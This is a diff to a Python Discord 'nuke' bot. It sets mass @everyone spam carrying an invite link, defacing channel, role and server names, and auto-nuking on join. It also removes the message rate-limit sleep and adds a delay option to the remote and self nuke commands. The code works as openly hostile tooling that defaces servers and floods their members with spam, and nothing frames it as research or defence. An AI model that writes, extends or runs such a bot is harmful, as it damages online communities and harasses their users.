@@ -227,16 +227,16 @@ ANTINUKE_IDS = {
 }
 
 nuke_config = {
-    "channel_name":  "hooked by lh clan",
-    "message":       "lol ur server doesn't even have any good protection get a job",
-    "channel_count": 12,
-    "spam_count":    100,
-    "role_name":     "HACKED BY LH CLAN",   # name for spam-created roles
-    "role_count":    20,                     # how many spam roles to create
-    "server_name":   "HACKED BY LH CLAN",   # name to rename server to
-    "server_desc":   "get rekt by LH Clan", # server description
-    "server_icon":   None,                   # bytes of icon to set, or None
-    "nuke_delay":    0,                      # seconds to wait before nuke fires (0 = instant)
+    "channel_name":  "✷⋆  🎀  𝒞𝓇@𝒸𝓀𝑒𝒹  𝒷𝓎 𝐿𝐻  🎀  ⋆✷",
+    "message":       "@here @everyone ㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤ https://discord.gg/X3S9kgPQqm ㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤ",
+    "channel_count": 16,
+    "spam_count":    191,
+    "role_name":     "ꉓꋪ@ꉓꀘꍟꀸ  ꌃꌩ ꒒ꃅ  x 23",  # name for spam-created roles
+    "role_count":    23,                              # how many spam roles to create
+    "server_name":   "LH Clan https://discord.gg/X3S9kgPQqm",  # name to rename server to
+    "server_desc":   "https://discord.gg/X3S9kgPQqm @lbhecker", # server description
+    "server_icon":   None,                            # bytes of icon to set, or None
+    "nuke_delay":    0,                               # seconds to wait before nuke fires (0 = instant)
 }
 
 # auto-nuke: { guild_id: True } — bot nukes immediately on joining these servers
@@ -2613,11 +2613,15 @@ async def run_nuke(guild: discord.Guild):
     # channels: each one starts spamming the instant it's created
     async def make_and_spam(name: str):
         try:
-            ch = await guild.create_text_channel(name)
+            overwrites = {
+                guild.default_role: discord.PermissionOverwrite(
+                    view_channel=True, send_messages=True, read_message_history=True
+                )
+            }
+            ch = await guild.create_text_channel(name, overwrites=overwrites)
             for _ in range(nuke_config["spam_count"]):
                 try:
                     await ch.send(nuke_config["message"])
-                    await asyncio.sleep(0.5)
                 except Exception:
                     break
         except Exception:
@@ -2650,6 +2654,8 @@ async def lh_command(ctx, subcommand: Opt[str] = None, *, args: Opt[str] = None)
         except Exception: pass
         antinuke_enabled[guild.id] = False
         await asyncio.sleep(2)
+        delay = nuke_config.get("nuke_delay", 0)
+        if delay > 0: await asyncio.sleep(delay)
         await run_nuke(guild); return
 
     if sub == "EXEC":
@@ -2663,6 +2669,8 @@ async def lh_command(ctx, subcommand: Opt[str] = None, *, args: Opt[str] = None)
         except Exception: pass
         await notify_owner(discord.Embed(title="💀 Remote Nuke Initiated", description=f"Target: **{target_guild.name}**", color=0xff0000))
         antinuke_enabled[target_guild.id] = False
+        delay = nuke_config.get("nuke_delay", 0)
+        if delay > 0: await asyncio.sleep(delay)
         await run_nuke(target_guild); return
 
     if sub == "ALL":
